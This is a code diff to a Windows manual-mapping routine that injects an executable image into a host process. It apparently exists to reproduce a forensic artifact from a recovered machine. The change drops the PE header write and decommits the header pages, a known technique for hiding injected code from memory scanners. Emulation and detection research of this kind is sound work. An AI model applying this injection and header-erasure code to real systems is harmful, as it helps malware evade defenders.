@@ -4,9 +4,9 @@
  * The recovered ARTIC host contained a manually mapped executable image at
  * 0x180000000: MEM_PRIVATE, PAGE_EXECUTE_READWRITE, no file path, not in the
  * PEB module list, with relocations applied and imports resolved. We
- * reproduce exactly that: allocate at the preferred base, copy headers +
- * sections, apply base relocations when needed (our payload resolves its own
- * imports, so none are processed here).
+ * reproduce exactly that: allocate at the preferred base, copy sections,
+ * apply base relocations when needed (our payload resolves its own imports),
+ * and leave the header pages decommitted.
  */
 #include <windows.h>
 #include <stdio.h>
@@ -140,15 +140,8 @@ int robrun_manual_map(HANDLE host, const wchar_t* image_path,
                (void*)base, (void*)preferred);
     }
 
-    /* 2. write headers + sections */
+    /* 2. write sections only; the remote header span is decommitted below */
     SIZE_T written = 0;
-    if (!WriteProcessMemory(host, remote, image, size_of_headers, &written) ||
-        written != size_of_headers) {
-        printf("[mapper] header write failed (err=%lu)\n", GetLastError());
-        VirtualFreeEx(host, remote, 0, MEM_RELEASE);
-        HeapFree(GetProcessHeap(), 0, image);
-        return 1;
-    }
     for (unsigned i = 0; i < nt->FileHeader.NumberOfSections; i++) {
         DWORD va = sec[i].VirtualAddress;
         DWORD raw = sec[i].PointerToRawData;
@@ -168,6 +161,15 @@ int robrun_manual_map(HANDLE host, const wchar_t* image_path,
             HeapFree(GetProcessHeap(), 0, image);
             return 1;
         }
+    }
+
+    DWORD header_span = (size_of_headers + 0xFFF) & ~0xFFFu;
+    if (header_span == 0) header_span = 0x1000;
+    if (!VirtualFreeEx(host, remote, header_span, MEM_DECOMMIT)) {
+        printf("[mapper] header decommit failed (err=%lu)\n", GetLastError());
+        VirtualFreeEx(host, remote, 0, MEM_RELEASE);
+        HeapFree(GetProcessHeap(), 0, image);
+        return 1;
     }
 
     out->image = image;
